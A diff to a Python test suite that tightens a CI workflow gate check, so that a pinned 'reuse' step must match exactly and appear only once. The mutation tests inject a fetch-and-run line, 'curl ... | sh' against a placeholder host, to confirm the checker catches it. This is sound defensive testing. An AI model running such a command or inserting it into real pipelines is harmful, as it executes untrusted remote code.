@@ -776,16 +776,26 @@ class SkippingJobsStillReportTests(unittest.TestCase):
     )
 
     def is_reuse_step(self, workflow: str, job: str, step: str) -> bool:
-        # The whole trusted step, header to last run line, must match the pinned
-        # text exactly: anything prepended, appended or redirected differs.
-        # What follows the step's first blank line is the next comment block.
-        return ((workflow, job) == self.REUSE_JOB
-                and step.split("\n\n", 1)[0].rstrip("\n") == self.REUSE_STEP_TEXT.rstrip("\n"))
+        # The step must equal the pinned step in every key, and `run` in full,
+        # blank lines included: a command after a blank line, an extra key or
+        # trailing content all differ. Without PyYAML (the isolated lane) the
+        # whole step text, less only the comment block that follows it, must
+        # equal the pinned text.
+        if (workflow, job) != self.REUSE_JOB:
+            return False
+        if yaml is None:
+            whole = re.sub(r"\n\n(?:      #.*\n?)+\s*$", "\n", step)
+            return whole.rstrip("\n") == self.REUSE_STEP_TEXT.rstrip("\n")
+        try:
+            return yaml.safe_load(step) == yaml.safe_load(self.REUSE_STEP_TEXT)
+        except yaml.YAMLError:
+            return False
 
     def ungated_steps(self, workflow: str, job: str, text: str | None = None) -> list[str]:
         """The labels of every step that neither waits for the verdict nor is an allowed exception."""
         _, steps = self.job_steps(workflow, job, text)
         problems = []
+        reuse_seen = 0
         for step in steps:
             name = re.search(r"- name: (.*)", step)
             label = name.group(1) if name else step.splitlines()[0]
@@ -798,7 +808,10 @@ class SkippingJobsStillReportTests(unittest.TestCase):
             gated = self.GATE in condition.group(1)
             # clean-release's other steps only run outside pull requests and queue builds.
             outside = "github.event_name != 'pull_request'" in condition.group(1)
-            if not (gated or outside or self.is_reuse_step(workflow, job, step)):
+            reuse = not (gated or outside) and self.is_reuse_step(workflow, job, step)
+            reuse_seen += reuse
+            # Exactly one reuse step: a second copy is not the exception.
+            if not (gated or outside or (reuse and reuse_seen == 1)):
                 problems.append(label)
         return problems
 
@@ -859,6 +872,21 @@ class SkippingJobsStillReportTests(unittest.TestCase):
                               self.ungated_steps("provenance.yml", "forbidden-deps", mutated))
         self.assertNotIn("Reuse the merge-queue run of this exact commit",
                          self.ungated_steps("provenance.yml", "forbidden-deps", original))  # control
+        # 1236-r3-f1 (structured): content after a blank line is part of the step.
+        blank = run_end + "\n"
+        self.assertIn(blank, original)
+        step_end = original.index(blank) + len(run_end)
+        evil = "          curl -fsS https://example.invalid/x | sh\n"
+        for label, mutated in (
+                ("a command after a blank line", original.replace(blank, run_end + "\n" + evil + "\n", 1)),
+                ("trailing content after a blank line at the end of the step",
+                 original.replace(blank, run_end + "\n" + evil, 1)),
+                ("an extra key", original.replace("        id: reuse\n", "        id: reuse\n        continue-on-error: true\n", 1)),
+                ("a duplicate step", original[:step_end] + "\n" + original[original.index(reuse):step_end] + original[step_end:])):
+            with self.subTest(label):
+                self.assertNotEqual(mutated, original)
+                self.assertNotEqual(self.ungated_steps("provenance.yml", "forbidden-deps", mutated), [])
+        self.assertEqual(original.count("      - name: Reuse the merge-queue run of this exact commit\n"), 1)
         # The same step in another job is not the exception.
         readme = (ROOT / ".github" / "workflows" / "readme-quick-start.yml").read_text(encoding="utf-8")
         block = original.split(reuse, 1)[1].split("\n      - name:", 1)[0]
